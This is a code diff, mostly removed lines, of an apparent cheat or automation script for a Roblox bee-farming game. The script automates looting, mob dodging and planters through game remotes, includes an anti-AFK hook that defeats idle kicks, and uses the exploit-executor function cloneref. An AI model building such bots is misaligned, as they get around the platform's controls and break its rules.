-			hazards[#hazards + 1] = { position = center, radius = danger }
-		end
-	end
-	return hazards
-end
 
-function Actions.safePosition(position, radius, hazards)
-	for _, hazard in ipairs(hazards or Actions.hazards(radius)) do
-		local center = hazard.position
-		if Vector3.new(center.X - position.X, 0, center.Z - position.Z).Magnitude < hazard.radius then
-			return false
-		end
-	end
-	return true
-end
 
-function Actions.bossFieldPoints(field)
-	local x, z = field.Size.X / 2 - 5, field.Size.Z / 2 - 5
-	local points = {}
-	for _, offset in ipairs({ { -x, -z }, { 0, -z }, { x, -z }, { x, 0 }, { x, z }, { 0, z }, { -x, z }, { -x, 0 } }) do
-		points[#points + 1] = field.CFrame:PointToWorldSpace(Vector3.new(offset[1], 3, offset[2]))
-	end
-	return points
-end
 
-function Actions.bossAlive(character, generation)
-	local current, humanoid, root = Game.character()
-	return Mover.isValid(generation) and current == character and humanoid ~= nil and root ~= nil
-end
 
-function Actions.cancelMovement()
-	Runtime.movementSerial = (Runtime.movementSerial or 0) + 1
-	Mover.cancel()
-	local _, humanoid, root = Game.character()
-	if root then
-		humanoid:MoveTo(root.Position)
-		root.AssemblyLinearVelocity = Vector3.zero
-	end
-end
 
-function Actions.walkBossPoint(position, generation, radius, character, interrupt, continuous, token)
-	character = character or select(1, Game.character())
-	if not Actions.bossAlive(character, generation) then
-		return false
-	end
-	if not continuous then
-		Actions.cancelMovement()
-	else
-		Runtime.movementSerial = (Runtime.movementSerial or 0) + 1
-	end
-	local serial = Runtime.movementSerial
-	local _, humanoid, root = Game.character()
-	local started, previous, stalled = os.clock(), root.Position, 0
-	local limit = math.max(8, (root.Position - position).Magnitude / math.max(16, humanoid.WalkSpeed) + 4)
-	local arrived, frame = false, 1 / 60
-	while Actions.bossAlive(character, generation) and Runtime.movementSerial == serial and os.clock() - started < limit do
-		if interrupt and interrupt() then
-			break
-		end
-		if token and not token.Parent then
-			arrived = true
-			break
-		end
-		local delta = Vector3.new(position.X - root.Position.X, 0, position.Z - root.Position.Z)
-		local distance = delta.Magnitude
-		if distance < (radius or 8) then
-			arrived = true
-			break
-		end
-		local direction = delta.Unit
-		if token then
-			local stride = humanoid.WalkSpeed * frame * 2
-			if stride > distance then
-				direction = Vector3.new(delta.X / stride, 0, delta.Z / stride)
-			end
-		end
-		humanoid:Move(direction, false)
-		local elapsed = Services.RunService.PreRender:Wait()
-		frame = math.clamp(tonumber(elapsed) or 1 / 60, 1 / 60, 0.15)
-		if os.clock() - started > 0.2 and (root.Position - previous).Magnitude < 0.1 then
-			stalled += tonumber(elapsed) or 1 / 60
-			if stalled > 0.1 then
-				break
-			end
-		else
-			previous, stalled = root.Position, 0
-		end
-	end
-	if Runtime.movementSerial == serial and (not continuous or not arrived) then
-		humanoid:Move(Vector3.zero, false)
-		local velocity = root.AssemblyLinearVelocity
-		root.AssemblyLinearVelocity = Vector3.new(0, velocity.Y, 0)
-	end
-	return arrived and Actions.bossAlive(character, generation)
-end
 
-function Actions.escapeFieldMobs(field, generation, character, hazards, refreshHazards, interrupt)
-	local _, _, root = Game.character()
-	if not root or Actions.safePosition(root.Position, nil, hazards) then
-		return false
-	end
-	local target, score
-	for _, point in ipairs(Actions.bossFieldPoints(field)) do
-		local clearance = math.huge
-		for _, hazard in ipairs(hazards) do
-			local d = Vector3.new(point.X - hazard.position.X, 0, point.Z - hazard.position.Z).Magnitude
-			clearance = math.min(clearance, d - hazard.radius)
-		end
-		local rank = clearance - (root.Position - point).Magnitude * 0.05
-		if not score or rank > score then
-			target, score = point, rank
-		end
-	end
-	if target and (target - root.Position).Magnitude > 3 then
-		Stats.currentTask = "Escaping Mobs"
-		Logger.task("[Escape] Moving to safe field spot")
-		local nextCheck = 0
-		Actions.walkBossPoint(target, generation, 3, character, function()
-			if interrupt and interrupt() then
-				return true
-			end
-			local now = os.clock()
-			if now < nextCheck then
-				return false
-			end
-			nextCheck = now + 0.15
-			local current = refreshHazards and refreshHazards() or Actions.hazards()
-			return Actions.safePosition(root.Position, nil, current)
-		end)
-	else
-		Actions.cancelMovement()
-	end
-	Services.RunService.Heartbeat:Wait()
-	return true
-end
 
-function Actions.dodgeMobs(gen, field)
-	if not Config.autoDodgeMobs then
-		return false
-	end
-	local character, humanoid, root = Game.character()
-	if not character or not humanoid or not root then
-		return false
-	end
-	field = field or Game.fieldPart(Game.activeFieldName())
-	if not field or not Game.inField(root.Position, field) then
-		return false
-	end
-	local hazards = Actions.hazards()
-	if Actions.safePosition(root.Position, nil, hazards) then
-		return false
-	end
-	return Actions.escapeFieldMobs(field, gen, character, hazards)
-end
 
 Actions.SproutLoot = {
 	["Gold Egg"] = { "1471849394" },
@@ -3667,9 +1615,6 @@ Actions.LOOT_TOP_RANK = 7
 Actions.SPROUT_GIVE_UP_SECONDS = 1200
 Actions.LOOT_TRIES = 3
 
-function Actions.lootKey(text)
-	return (text:lower():gsub("[^%w]", ""))
-end
 
 function Actions.tierOf(name)
 	for rank, names in ipairs(Actions.LootOrder) do
@@ -3684,150 +1629,8 @@ Actions.LOOT_MATERIAL_RANK, Actions.LOOT_FRUIT_RANK = Actions.tierOf("Glue"), Ac
 
 Actions.LOOT_MATERIAL_WORTH = 50
 
-function Actions.lootWorth(rank)
-	if rank <= Actions.LOOT_MATERIAL_RANK then
-		return Actions.LOOT_MATERIAL_WORTH * 0.85 ^ (rank - Actions.LOOT_MATERIAL_RANK)
-	end
-	return 0.85 ^ (rank - Actions.LOOT_FRUIT_RANK)
-end
 
-function Actions.lootTable(eggTypes)
-	local byName, loot = {}, {}
-	local function add(icon, rank)
-		if icon and loot[icon] == nil then
-			loot[icon] = { Actions.lootWorth(rank), rank }
-		end
-	end
-	for rank, names in ipairs(Actions.LootOrder) do
-		for _, name in ipairs(names) do
-			byName[Actions.lootKey(name)] = rank
-			for _, icon in ipairs(Actions.SproutLoot[name] or {}) do
-				add(icon, rank)
-			end
-		end
-	end
-	for _, icon in ipairs(Actions.LootIgnoredIcons) do
-		loot[icon] = { 0, math.huge }
-	end
-	local function rankOf(text)
-		if type(text) ~= "string" then
-			return nil
-		end
-		local key = Actions.lootKey(text)
-		return byName[key] or byName[key .. "egg"]
-	end
-	local last = #Actions.LootOrder + 1
-	local function unlistedRank(...)
-		for i = 1, select("#", ...) do
-			local text = select(i, ...)
-			if type(text) == "string" then
-				local key = Actions.lootKey(text)
-				if Actions.LootIgnoredNames[key] then
-					return nil
-				end
-				if key:sub(-3) == "egg" then
-					return 1
-				end
-			end
-		end
-		return last
-	end
-	local items = {}
-	for key, item in pairs(type(eggTypes) == "table" and eggTypes or {}) do
-		if type(item) == "table" then
-			local rank = rankOf(key) or rankOf(item.DisplayName) or rankOf(item.Name)
-			if rank then
-				for _, field in ipairs({ "Icon", "ProportionateIcon" }) do
-					add(type(item[field]) == "string" and item[field]:match("%d+") or nil, rank)
-				end
-			else
-				items[#items + 1] = { key, item }
-			end
-		end
-	end
-	for name, icons in pairs(Actions.SproutLoot) do
-		local rank = unlistedRank(name)
-		for _, icon in ipairs(rank and icons or {}) do
-			add(icon, rank)
-		end
-	end
-	for _, entry in ipairs(items) do
-		local key, item = entry[1], entry[2]
-		local rank = unlistedRank(key, item.DisplayName, item.Name)
-		if rank then
-			for _, field in ipairs({ "Icon", "ProportionateIcon" }) do
-				add(type(item[field]) == "string" and item[field]:match("%d+") or nil, rank)
-			end
-		end
-	end
-	return loot
-end
 
-function Actions.pickLoot(tokens, origin, speed, keep)
-	local cell, grid = Actions.LOOT_CLUSTER, {}
-	local function cellKey(x, z)
-		return (x + 4096) * 8192 + (z + 4096)
-	end
-	for _, entry in ipairs(tokens) do
-		entry.cx, entry.cz = math.floor(entry.position.X / cell), math.floor(entry.position.Z / cell)
-		local key = cellKey(entry.cx, entry.cz)
-		local bucket = grid[key]
-		if not bucket then
-			bucket = {}
-			grid[key] = bucket
-		end
-		bucket[#bucket + 1] = entry
-	end
-	speed = math.max(speed or 0, 1)
-	for _, entry in ipairs(tokens) do
-		local x, z = entry.position.X, entry.position.Z
-		local total, count = 0, 0
-		for dx = -1, 1 do
-			for dz = -1, 1 do
-				for _, other in ipairs(grid[cellKey(entry.cx + dx, entry.cz + dz)] or {}) do
-					local ox, oz = other.position.X - x, other.position.Z - z
-					if ox * ox + oz * oz <= cell * cell then
-						total += other.value
-						count += 1
-					end
-				end
-			end
-		end
-		local fx, fz = x - origin.X, z - origin.Z
-		entry.distance = math.sqrt(fx * fx + fz * fz)
-		if Actions.LOOT_MODE == "nearest" then
-			entry.score = 1 / (entry.distance / speed + Actions.LOOT_SWEEP)
-		else
-			entry.score = total / (entry.distance / speed + count * Actions.LOOT_SWEEP)
-		end
-		entry.top = (entry.rank or math.huge) <= Actions.LOOT_TOP_RANK
-	end
-	table.sort(tokens, function(a, b)
-		if a.top ~= b.top then
-			return a.top
-		end
-		if a.top then
-			if a.rank ~= b.rank then
-				return a.rank < b.rank
-			end
-			return a.distance < b.distance
-		end
-		return a.score > b.score
-	end)
-	if keep ~= nil and tokens[1] and not tokens[1].top then
-		for index = 2, #tokens do
-			local entry = tokens[index]
-			if entry.token == keep then
-				if entry.score * Actions.LOOT_SWITCH >= tokens[1].score then
-					table.remove(tokens, index)
-					table.insert(tokens, 1, entry)
-				end
-				break
-			end
-		end
-	end
-	return tokens
-end
 
 Actions.SproutRarities = { "Basic", "Rare", "Epic", "Legendary", "Supreme", "Gummy", "Moon", "Festive" }
 
@@ -3844,10 +1647,6 @@ Actions.SproutOptions = {
 	Unknown = "farmbasic",
 }
 
-function Actions.sproutAllowed(config, rarity)
-	local key = Actions.SproutOptions[rarity]
-	return key ~= nil and config[key] ~= false
-end
 
 Actions.SproutRank = {
 	Unknown = 0,
@@ -3862,97 +1661,10 @@ Actions.SproutRank = {
 	Festive = 8,
 }
 
-function Actions.lootSkipped(icon)
-	return icon == "1472135114" or icon == "2028574353"
-end
 
-function Actions.bossPathClear(from, to, center, radius)
-	local dx, dz = to.X - from.X, to.Z - from.Z
-	local length = dx * dx + dz * dz
-	local t = length > 0 and math.clamp(((center.X - from.X) * dx + (center.Z - from.Z) * dz) / length, 0, 1) or 0
-	local x, z = from.X + dx * t - center.X, from.Z + dz * t - center.Z
-	local distance = x * x + z * z
-	return distance >= radius * radius, distance
-end
 
-function Actions.fieldPathSafe(from, to, hazards)
-	for _, hazard in ipairs(hazards) do
-		if not Actions.bossPathClear(from, to, hazard.position, hazard.radius) then
-			return false
-		end
-	end
-	return true
-end
 
-function Actions.pickSproutLoot(candidates, rootPosition, character, hazards, frame)
-	if #candidates == 0 then
-		Runtime.lootTarget = nil
-		return nil
-	end
-	local humanoid = character and character:FindFirstChildOfClass("Humanoid")
-	local speed = humanoid and humanoid.WalkSpeed or 0
-	for _, entry in ipairs(Actions.pickLoot(candidates, rootPosition, speed > 0 and speed or 30, Runtime.lootTarget)) do
-		if Actions.safePosition(entry.position, nil, hazards) then
-			local direct = Actions.fieldPathSafe(rootPosition, entry.position, hazards)
-			if direct or frame then
-				Runtime.lootTarget = entry.token
-				return { entry.token, entry.icon, not direct }
-			end
-		end
-	end
-	Runtime.lootTarget = nil
-	return nil
-end
 
-function Actions.sproutType(sprout)
-	if sprout.Name ~= "Sprout" or not sprout:IsA("BasePart") then
-		return nil
-	end
-	local colors = {
-		["Sage green"] = "Basic",
-		["Light grey metallic"] = "Rare",
-		["Medium blue"] = "Moon",
-		Alder = "Gummy",
-		["New Yeller"] = "Epic",
-		["Gold"] = "Epic",
-		["Pastel blue-green"] = "Legendary",
-		["Teal"] = "Legendary",
-		["Lime green"] = "Supreme",
-	}
-	local known = {
-		Basic = true,
-		Rare = true,
-		Epic = true,
-		Legendary = true,
-		Supreme = true,
-		Gummy = true,
-		Moon = true,
-		Festive = true,
-	}
-	for _, key in ipairs({ "Rarity", "SproutType", "Type" }) do
-		local value = sprout:GetAttribute(key)
-		if type(value) == "string" and known[value] then
-			return value
-		end
-	end
-	local named = colors[sprout.BrickColor.Name]
-	if named then
-		return named
-	end
-	local c = sprout.Color
-	if c then
-		if c.R > 0.55 and c.G > 0.4 and c.B < 0.3 then
-			return "Epic"
-		end
-		if c.G > 0.5 and c.B > 0.45 and c.R < c.G * 0.8 and c.R < c.B * 0.8 then
-			return "Legendary"
-		end
-		if c.G > 0.8 and c.R < 0.45 and c.B < 0.45 then
-			return "Supreme"
-		end
-	end
-	return "Unknown"
-end
 
 function Actions.tokenIcon(token)
 	local decal = token:FindFirstChild("FrontDecal") or token:FindFirstChildWhichIsA("Decal") or token:FindFirstChildWhichIsA("Texture")
@@ -3962,133 +1674,11 @@ function Actions.tokenIcon(token)
 	return ""
 end
 
-function Actions.lootGiveUp(pending, generation, label)
-	if Mover.isValid(generation) then
-		pending.tries = (pending.tries or 0) + 1
-	end
-	if (pending.tries or 0) < Actions.LOOT_TRIES then
-		return false
-	end
-	Logger.info("Gave up on unreachable " .. label .. " loot after " .. Actions.LOOT_TRIES .. " tries")
-	return true
-end
 
-function Actions.lootValues()
-	Runtime.sproutLootValues = Runtime.sproutLootValues or Actions.lootTable(nil)
-	return Runtime.sproutLootValues
-end
 
-function Actions.findSprout()
-	if not Config.farmSprouts then
-		return nil
-	end
-	local sprouts = workspace:FindFirstChild("Sprouts")
-	local rank = Actions.SproutRank
-	local best, bestType
-	for _, sprout in ipairs(sprouts and sprouts:GetChildren() or {}) do
-		local kind = Actions.sproutType(sprout)
-		if kind == "Unknown" and not Runtime.unknownSproutColours[sprout.BrickColor.Name] then
-			Runtime.unknownSproutColours[sprout.BrickColor.Name] = true
-			Logger.info("Sprout of unknown rarity, colour " .. sprout.BrickColor.Name .. " (farmed when Basic sprouts are on)")
-		end
-		if kind ~= nil and not Runtime.completedSprouts[sprout] and Actions.sproutAllowed(Config, kind) and (not best or rank[kind] > rank[bestType]) then
-			best, bestType = sprout, kind
-		end
-	end
-	return best, bestType
-end
 
-function Actions.walkToPosition(position, gen, stopDistance, timeout)
-	local character, humanoid, root = Game.character()
-	if not character or not humanoid or not root then
-		return false
-	end
-	stopDistance = tonumber(stopDistance) or 4
-	timeout = tonumber(timeout) or 12
-	local started = os.clock()
-	local lastCommand = 0
-	while Mover.isValid(gen) and os.clock() - started < timeout do
-		if not root.Parent or not humanoid.Parent then
-			return false
-		end
-		local distance = (root.Position - position).Magnitude
-		if distance <= stopDistance then
-			humanoid:Move(Vector3.zero, false)
-			return true
-		end
-		if os.clock() - lastCommand >= 0.45 then
-			humanoid:MoveTo(position)
-			lastCommand = os.clock()
-		end
-		Services.RunService.Heartbeat:Wait()
-	end
-	humanoid:Move(Vector3.zero, false)
-	return Mover.isValid(gen) and (root.Position - position).Magnitude <= stopDistance + 3
-end
 
-function Actions.scanSproutLoot(field)
-	local candidates = {}
-	local folder = workspace:FindFirstChild("Collectibles")
-	if not field or not folder then
-		return candidates
-	end
-	local values = Actions.lootValues()
-	for _, token in ipairs(folder:GetChildren()) do
-		if tokenUsable(token, 0.9) and Game.inField(token.Position, field) and Actions.tokenAllowed(token) then
-			local icon = Actions.tokenIcon(token)
-			local loot = values[icon]
-			if loot and loot[1] > 0 then
-				candidates[#candidates + 1] = { position = token.Position, value = loot[1], rank = loot[2], token = token, icon = icon }
-			end
-		end
-	end
-	return candidates
-end
 
-function Actions.finishSproutLoot(gen)
-	local pending = Runtime.pendingSproutLoot
-	if not pending then
-		return true
-	end
-	local character = Game.character()
-	if not character then
-		return false
-	end
-	local field = Game.fieldPart(Game.activeFieldName())
-	Stats.currentTask = "Sprouts"
-	local tokens, complete = 0, false
-	local deadline = os.clock() + 40
-	while Mover.isValid(gen) and os.clock() < deadline do
-		local _, _, root = Game.character()
-		if not root then
-			break
-		end
-		local hazards = Actions.hazards(tonumber(Config.dodgeMobRadius) or 13)
-		local best = Actions.pickSproutLoot(Actions.scanSproutLoot(field), root.Position, character, hazards, field and field.CFrame)
-		if not best then
-			complete = true
-			break
-		end
-		Mover.moveTo(best[1].Position + Vector3.new(0, 1.5, 0), gen, true)
-		if not best[1].Parent then
-			tokens = tokens + 1
-			Stats.tokensCollected = Stats.tokensCollected + 1
-		end
-		Services.RunService.Heartbeat:Wait()
-	end
-	pending.tokens = (pending.tokens or 0) + tokens
-	if not complete and not Actions.lootGiveUp(pending, gen, "sprout") then
-		return Mover.isValid(gen)
-	end
-	Runtime.completedSprouts[pending.object] = true
-	Stats.sproutsDone = Stats.sproutsDone + 1
-	Logger.task(("[Sprout] Destroyed %s sprout (%d drops)"):format(tostring(pending.kind), pending.tokens))
-	Runtime.pendingSproutLoot = nil
-	if Runtime.activeSprout and Runtime.activeSprout.object == pending.object then
-		Runtime.activeSprout = nil
-	end
-	return true
-end
 
 Actions.PlanterChoices = { preset = { "Blue", "Red", "White", "Custom" } }
 Actions.PlanterPresets = {
@@ -4205,23 +1795,6 @@ function Actions.normalizePlanters(options)
 	end
 end
 
-function Actions.planterReady()
-	local options = Config.pl
-	if next(options.allowed) == nil then
-		return false, "Pick at least one planter"
-	end
-	local selected = false
-	for nectar in pairs(Actions.NectarFields) do
-		selected = selected or options[nectar] == true
-	end
-	if not selected then
-		return false, "Pick at least one nectar"
-	end
-	if not options.harvestpct and not options.harvesttime then
-		return false, "Pick a harvest rule"
-	end
-	return true
-end
 
 function Actions.planterTypes()
 	if not Runtime.planterTypes then
@@ -4233,15 +1806,6 @@ function Actions.planterTypes()
 	return Runtime.planterTypes
 end
 
-function Actions.eggTypes()
-	if not Runtime.eggTypes then
-		local ok, types = pcall(function()
-			return require(Services.ReplicatedStorage.EggTypes).GetTypes()
-		end)
-		Runtime.eggTypes = ok and type(types) == "table" and types or {}
-	end
-	return Runtime.eggTypes
-end
 
 function Actions.localPlanterModule()
 	if not Runtime.localPlantersMod then
@@ -4388,138 +1952,15 @@ function Actions.ownedPlanters()
 	return owned, true
 end
 
-function Actions.planterInventory()
-	local ok, eggs = pcall(function()
-		return require(Services.ReplicatedStorage.ClientStatCache):Update("Eggs")
-	end)
-	if not ok or type(eggs) ~= "table" then
-		return nil
-	end
-	local result = {}
-	for eggKey, eggType in pairs(Actions.eggTypes()) do
-		if
-			type(eggType) == "table"
-			and type(eggType.DisplayName) == "string"
-			and eggType.DisplayName:find("Planter", 1, true)
-			and (tonumber(eggs[eggKey]) or 0) > 0
-		then
-			result[eggType.DisplayName] = { key = eggKey, count = eggs[eggKey] }
-		end
-	end
-	return result
-end
 
-function Actions.finishPlanterLoot(gen)
-	local pending = Actions.PendingPlanterLoot
-	if not pending then
-		return true
-	end
-	if not Mover.isValid(gen) then
-		return false
-	end
-	Stats.currentTask = "Planters"
-	Actions.lootPlanterDrops(pending.origin, pending.range, gen)
-	Stats.plantersHarvested = Stats.plantersHarvested + 1
-	Actions.PendingPlanterLoot = nil
-	Logger.task("[Planters] Harvested " .. pending.name)
-	return true
-end
 
-function Actions.planterDefinition(name)
-	for _, definition in pairs(Actions.planterTypes()) do
-		if definition.DisplayName == name then
-			return definition
-		end
-	end
-	return {}
-end
 
-function Actions.planterFieldPressure(name)
-	local record = Stats.planterFields and Stats.planterFields[name]
-	return type(record) == "table"
-			and math.max(
-				0,
-				(tonumber(record.pressure) or 0) - math.max(0, os.time() - (tonumber(record.at) or os.time()))
-			)
-		or 0
-end
 
-function Actions.observePlanterField(planter, field, harvested)
-	if not field then
-		return
-	end
-	Stats.planterFields = Stats.planterFields or {}
-	local pressure = Actions.planterFieldPressure(field.Name)
-	local measured = Utils.number(planter.FieldDeg, nil, 0, 1)
-	if measured then
-		pressure = measured * 48 * 3600
-	end
-	if harvested then
-		local definition = Actions.planterDefinition(Actions.planterName(planter))
-		pressure += 3600 + (tonumber(definition.MaxGrowth) or (Actions.PlanterHours[Actions.planterName(planter)] or 2) * 3600) * Utils.number(
-			planter.GrowthPercent,
-			0,
-			0,
-			1
-		)
-	end
-	Stats.planterFields[field.Name] = { at = os.time(), pressure = math.min(48 * 3600, pressure) }
-end
 
-function Actions.planterFieldScore(name, field, nectar)
-	local definition = Actions.planterDefinition(name)
-	local multipliers = definition.GrowthMultipliers or {}
-	local growth = (multipliers.Zones or {})[field.Name] or 1
-	local colors, total = 0, 0
-	for _, color in ipairs({ "Red", "Blue", "White" }) do
-		local value = field:FindFirstChild(color)
-		local amount = value and tonumber(value.Value) or 0
-		colors += amount * ((multipliers.Colors or {})[color] or 1)
-		total += amount
-	end
-	if total > 0 then
-		growth *= colors / total
-	end
-	local kind = nectar:sub(1, 1):upper() .. nectar:sub(2)
-	local bonus = (definition.NectarMultipliers or {})[kind] or 1
-	local duration = tonumber(definition.MaxGrowth) or (Actions.PlanterHours[name] or 2) * 3600
-	return bonus * growth * duration / (duration + Actions.planterFieldPressure(field.Name))
-end
 
-function Actions.backoffLeft(key)
-	local all = Stats.backoff
-	local entry = type(all) == "table" and all[key]
-	return type(entry) == "table" and math.max(0, Utils.number(entry.at, 0, 0) - os.time()) or 0
-end
 
-function Actions.backoffFail(key)
-	local now = os.time()
-	local all = type(Stats.backoff) == "table" and Stats.backoff or {}
-	for name, entry in pairs(all) do
-		if type(entry) ~= "table" or now - Utils.number(entry.at, 0, 0) > Actions.PLANTER_BACKOFF_FORGET then
-			all[name] = nil
-		end
-	end
-	local fails = Utils.number(type(all[key]) == "table" and all[key].n, 0, 0) + 1
-	local delay = Actions.PLANTER_BACKOFF_STEPS[math.min(fails, #Actions.PLANTER_BACKOFF_STEPS)]
-	all[key] = { n = fails, at = now + delay }
-	Stats.backoff = all
-	return fails, delay
-end
 
-function Actions.backoffClear(key)
-	if type(Stats.backoff) == "table" then
-		Stats.backoff[key] = nil
-	end
-end
 
-function Actions.planterProblem(reason)
-	if Actions.planterWarning ~= reason then
-		Actions.planterWarning = reason
-		Logger.warn("[Planters] " .. reason)
-	end
-	Actions.backoffFail("planters")
-end
 
 function Actions.planterField(position, nearest)
 	local zones = workspace:FindFirstChild("FlowerZones")
@@ -4541,2044 +1982,20 @@ function Actions.planterField(position, nearest)
 	return best
 end
 
-function Actions.fieldAllowed(field, excludedFields)
-	return field ~= nil and not (excludedFields and excludedFields[field.Name])
-end
 
-function Actions.goToField(field, gen, interrupt)
-	return Mover.moveTo(field.Position + Vector3.new(0, 3, 0), gen, false, interrupt)
-end
 
-function Actions.harvestReady(growth, name, smoking, options, baseHours)
-	if (name == "Ticket Planter" or name == "Sticker Planter" or name == "Festive Planter") and growth < 1 then
-		return false
-	end
-	local ready = growth >= 1
-		or (options.harvestpct == true and growth * 100 >= options.harvestat)
-		or (options.harvesttime == true and baseHours ~= nil and growth * baseHours >= options.timetoharvest)
-	return ready and not (options.ignoresmoking == true and smoking)
-end
 
-function Actions.nectarBefore(left, right, options)
-	local leftLow = left.hours < options[left.name .. "min"]
-	local rightLow = right.hours < options[right.name .. "min"]
-	if leftLow ~= rightLow then
-		return leftLow
-	end
-	if leftLow and left.priority ~= right.priority then
-		return left.priority < right.priority
-	end
-	if left.hours ~= right.hours then
-		return left.hours < right.hours
-	end
-	if left.priority ~= right.priority then
-		return left.priority < right.priority
-	end
-	return left.name < right.name
-end
 
-function Actions.harvestPlanters(owned, generation, interrupt)
-	local function yield()
-		return interrupt ~= nil and interrupt()
-	end
-	for _, planter in ipairs(owned) do
-		if not Mover.isValid(generation) then
-			return false
-		end
-		if yield() then
-			return true
-		end
-		Actions.observePlanterField(planter, Actions.planterField(planter.Pos, true))
-		local growth = Utils.number(planter.GrowthPercent, 0, 0, 1)
-		local name = Actions.planterName(planter)
-		if
-			(growth >= 1 or Config.planters)
-			and Actions.harvestReady(growth, name, Actions.planterSmoking(planter), Config.pl, Actions.PlanterHours[name])
-		then
-			local field = Actions.planterField(planter.Pos, true)
-			if not field then
-				Actions.planterProblem("Waiting for the field of a ready planter")
-				Actions.planterNextCheck = os.clock() + 5
-				return Mover.isValid(generation)
-			end
-			if growth >= 1 or Actions.fieldAllowed(field, Config.pl.fieldsoff) then
-				if
-					not Actions.goToField(field, generation, interrupt)
-					or not Mover.moveTo(planter.Pos + Vector3.new(0, 3, 0), generation, false, interrupt)
-				then
-					if yield() then
-						return Mover.isValid(generation)
-					end
-					Actions.planterProblem("Could not reach a ready planter")
-					return Mover.isValid(generation)
-				end
-				Stats.currentTask = "Planters"
-				for _ = 1, 2 do
-					if planter.Active == false or not planter.PotModel or not planter.PotModel.Parent then
-						break
-					end
-					Game.fireRemote("PlanterModelCollect", planter.ActorID)
-					local deadline = os.clock() + 2.5
-					repeat
-						task.wait(0.2)
-					until not Mover.isValid(generation)
-						or planter.Active == false
-						or not planter.PotModel
-						or not planter.PotModel.Parent
-						or os.clock() > deadline
-				end
-				if planter.Active == false or not planter.PotModel or not planter.PotModel.Parent then
-					Actions.observePlanterField(planter, field, true)
-					Actions.PendingPlanterLoot = {
-						name = name,
-						field = field,
-						origin = planter.Pos + Vector3.new(0, 3, 0),
-						range = math.sqrt(field.Size.X * field.Size.X + field.Size.Z * field.Size.Z),
-					}
-					if not Actions.finishPlanterLoot(generation) then
-						return false
-					end
-				else
-					Actions.planterProblem("Planter harvest was not confirmed")
-					return Mover.isValid(generation)
-				end
-			end
-		end
-	end
-	return nil
-end
 
-function Actions.plantPlanters(generation, interrupt)
-	local function yield()
-		return interrupt ~= nil and interrupt()
-	end
-	local ready, reason = Actions.planterReady()
-	if not ready then
-		Actions.planterProblem(reason)
-		return Mover.isValid(generation)
-	end
-	local owned = Actions.ownedPlanters()
-	if #owned >= 3 or not Mover.isValid(generation) then
-		return Mover.isValid(generation)
-	end
-	local occupiedFields, occupiedTypes = {}, {}
-	for _, planter in ipairs(owned) do
-		local field = Actions.planterField(planter.Pos, true)
-		if field then
-			occupiedFields[field.Name] = true
-		end
-		occupiedTypes[Actions.planterName(planter)] = true
-	end
-	local hours, priorities = Actions.nectarHours(), {}
-	for nectar in pairs(Actions.NectarFields) do
-		if Config.pl[nectar] == true then
-			table.insert(priorities, {
-				name = nectar,
-				hours = hours[nectar] or 0,
-				priority = Utils.number(Config.pl[nectar .. "p"], 1, 1, 5),
-			})
-		end
-	end
-	table.sort(priorities, function(left, right)
-		return Actions.nectarBefore(left, right, Config.pl)
-	end)
-	local inventory = Actions.planterInventory()
-	if not inventory then
-		inventory = {}
-		for name in pairs(Config.pl.allowed) do
-			inventory[name] = true
-		end
-	end
-	for _, nectar in ipairs(priorities) do
-		if #owned >= 3 or not Mover.isValid(generation) then
-			break
-		end
-		local selected, rank = nil, -1
-		for name in pairs(inventory) do
-			local allowed = Config.pl.allowed[name] == true
-			if allowed and not occupiedTypes[name] and (Actions.PlanterRank[name] or 0) > rank then
-				selected, rank = name, Actions.PlanterRank[name] or 0
-			end
-		end
-		if selected then
-			local candidates = {}
-			local zones = workspace:FindFirstChild("FlowerZones")
-			for _, fieldName in ipairs(Actions.NectarFields[nectar.name]) do
-				local field = zones and zones:FindFirstChild(fieldName)
-				if not occupiedFields[fieldName] and Actions.fieldAllowed(field, Config.pl.fieldsoff) then
-					candidates[#candidates + 1] =
-						{ field = field, score = Actions.planterFieldScore(selected, field, nectar.name) }
-				end
-			end
-			table.sort(candidates, function(a, b)
-				return a.score > b.score or (a.score == b.score and a.field.Name < b.field.Name)
-			end)
-			for _, candidate in ipairs(candidates) do
-				local field, fieldName = candidate.field, candidate.field.Name
-				do
-					if yield() then
-						return Mover.isValid(generation)
-					end
-					if Actions.goToField(field, generation, interrupt) then
-						Stats.currentTask = "Planters"
-						Logger.info("[Planters] Planting " .. selected .. " at " .. fieldName)
-						Game.fireRemote("PlayerActivesCommand", { Name = selected })
-						task.wait(1)
-						local updated = Actions.ownedPlanters()
-						if #updated > #owned then
-							owned = updated
-							occupiedFields[fieldName], occupiedTypes[selected] = true, true
-						else
-							Actions.planterProblem("Planter placement was not confirmed")
-							return Mover.isValid(generation)
-						end
-					elseif yield() then
-						return Mover.isValid(generation)
-					else
-						Actions.planterProblem("Could not reach a planter field")
-						return Mover.isValid(generation)
-					end
-					break
-				end
-			end
-		end
-	end
-	Actions.planterWarning = nil
-	Actions.backoffClear("planters")
-	return Mover.isValid(generation)
-end
 
-local function setupAntiAFK()
-	local conn = LocalPlayer.Idled:Connect(function()
-		if Config.antiAFK and Runtime.alive then
-			pcall(function()
-				Services.VirtualUser:CaptureController()
-				Services.VirtualUser:ClickButton2(Vector2.new())
-			end)
-			Logger.info("[Anti-AFK] Prevented idle kick")
-		end
-	end)
-	table.insert(Runtime.connections, conn)
-end
-setupAntiAFK()
 
-local NiroX = (function()
-local function getService(n) return cloneref and cloneref(game:GetService(n)) or game:GetService(n) end
-local RunService, ReplicatedStorage, TweenService = getService("RunService"), getService("ReplicatedStorage"), getService("TweenService")
-local Lighting, HttpService, VirtualInputManager = getService("Lighting"), getService("HttpService"), getService("VirtualInputManager")
-local TeleportService = getService("TeleportService")
-local localPlayer = getService("Players").LocalPlayer
-local ScreenGui = localPlayer:FindFirstChild("PlayerGui") and localPlayer.PlayerGui:FindFirstChild("ScreenGui")
-local function auto() return setmetatable({}, { __index = function(t, k) local v = auto() rawset(t, k, v) return v end }) end
-Config.niroXAntilag = type(Config.niroXAntilag) == "table" and Config.niroXAntilag or {}
-local old = type(Config.perf) == "table" and Config.perf or {}
-local migrate = { tokens = "hidetokens", particles = "hideeffects", bees = "hidebees", flowers = "hidescenery", balloons = "hideballoons", textures = "destroytextures", decorations = "destroydecor", norender = "hide3d", players = "hideactors", bssui = "hidegameui", main = "antialag" }
-for _, k in ipairs({ "tokens", "particles", "precise", "dupedtokens", "stations", "bees", "flowers", "balloons", "textures", "decorations", "norender", "players", "bssui", "main" }) do
-	if Config.niroXAntilag[k] == nil then Config.niroXAntilag[k] = migrate[k] ~= nil and old[migrate[k]] == true end
-end
-local cfg = { antilag = Config.niroXAntilag, detected = {}, webhook = { enabled = false, url = "", dashboard = false, key = "", console = false } }
